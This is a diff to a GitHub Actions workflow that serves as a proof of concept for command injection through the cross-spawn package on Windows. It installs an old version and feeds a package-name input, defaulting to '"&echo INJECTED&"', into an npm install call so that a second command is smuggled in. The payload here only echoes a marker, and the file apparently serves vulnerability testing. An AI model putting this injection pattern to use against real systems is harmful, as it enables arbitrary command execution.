@@ -1,15 +1,23 @@
-name: cross-spawn CVE-2026-137199 PoC
+name: cross-spawn CVE PoC
 
 on:
-  workflow_dispatch:   
+  workflow_dispatch:
+    inputs:
+      package_name:
+        description: 'Package name to install (exploit command)'
+        required: true
+        default: '"&echo INJECTED&"'
 
 jobs:
   poc:
     runs-on: windows-latest
+    env:
+      PKG_INPUT: ${{ inputs.package_name }}
     steps:
       - name: Install vulnerable cross-spawn
-        run: npm install cross-spawn@7.0.5   # <7.1.0, CVE-2026-137199
+        run: npm install cross-spawn@7.0.3
 
-      - name: Run exploit attempt (visible payload)
+      - name: Install package (run exploit command)
         shell: cmd
-        run: node -e "require('cross-spawn').sync('npm', ['install', process.argv[1]])" "\"&echo INJECTED&\""
+        run: |
+          node -e "const r = require('cross-spawn').sync('npm', ['install', process.env.PKG_INPUT], { stdio: 'inherit' }); console.log('EXIT STATUS:', r.status);"
